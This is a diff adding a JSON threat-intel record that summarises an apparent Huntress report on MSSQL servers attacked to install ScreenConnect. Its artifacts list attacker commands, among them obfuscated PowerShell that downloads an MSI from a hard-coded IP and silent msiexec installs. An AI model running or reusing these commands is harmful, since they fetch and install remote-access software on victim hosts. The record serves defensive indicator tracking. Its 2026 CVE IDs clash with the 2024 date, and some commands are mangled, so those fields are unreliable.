@@ -1,0 +1,86 @@
+{
+ "id": "2024-03-28-huntress-mssql-to-screenconnect-huntress",
+ "source": "huntress",
+ "sourceName": "Huntress",
+ "title": "MSSQL to ScreenConnect | Huntress",
+ "url": "https://www.huntress.com/blog/mssql-to-screenconnect",
+ "published": "2024-03-28",
+ "summary": "Huntress continues to see MSSQL server systems being attacked, and in recent incidents have seen overlap with previous incidents, not only in the use of LOLBins, but also in IP addresses used by the threat actor.",
+ "techniques": [
+  "T1059.003",
+  "T1027"
+ ],
+ "cves": [
+  "CVE-2026-109618",
+  "CVE-2026-109619"
+ ],
+ "queries": [],
+ "artifacts": [
+  {
+   "kind": "file",
+   "platform": "windows",
+   "raw": "C:\\Windows\\system32\\cmd.exe",
+   "section": "The Attacks"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "\"C:\\Windows\\system32\\cmd.exe\" /c FINGER ADMIN@185.56.83.82",
+   "program": "cmd.exe",
+   "section": "The Attacks"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "msiexec /q /i c:windowstemp1.msi",
+   "program": "msiexec.exe",
+   "section": "The Attacks"
+  },
+  {
+   "kind": "file",
+   "platform": "windows",
+   "raw": "c:\\windows\\temp\\2.msi",
+   "section": "The Attacks"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "powershell -nop -c $ds = 'D' + 'Own' + 'LOa' + 'DfI' + 'le'; Invoke-Expression (New-Object Net.WebClient).$ds.Invoke(''http://95.179.241.10:23963/Bin/ConnectWiseControl.ClientSetup.msi?e=Access&y=Guest'', ''c:\\windows\\temp\\2.msi'')",
+   "program": "powershell.exe",
+   "section": "The Attacks"
+  },
+  {
+   "kind": "file",
+   "platform": "windows",
+   "raw": "c:\\windows\\temp\\1.msi",
+   "section": "The Attacks"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "msiexec /q /i c:\\windows\\temp\\1.msi",
+   "program": "msiexec.exe",
+   "section": "The Attacks"
+  },
+  {
+   "kind": "file",
+   "platform": "windows",
+   "raw": "c:\\windows\\temp\\m.msi",
+   "section": "The Attacks"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "\"C:\\Windows\\system32\\cmd.exe\" /c powershell -nop -c $ds = 'D' + 'Own' + 'LOa'' + 'DfI' + 'le'; Invoke-Expression (New-Object Net.WebClient).$ds.Invoke('http://95.179.241.10:23963/Bin/ConnectWiseControl.ClientSetup.msi?e=Access&y=Guest', 'c:\\windows\\temp\\m.msi')",
+   "program": "cmd.exe",
+   "section": "The Attacks"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "\"C:\\Windows\\system32\\cmd.exe\" /c msiexec /q /i c:\\windows\\temp\\m.msi",
+   "program": "cmd.exe",
+   "section": "The Attacks"
+  }
+ ]
+}
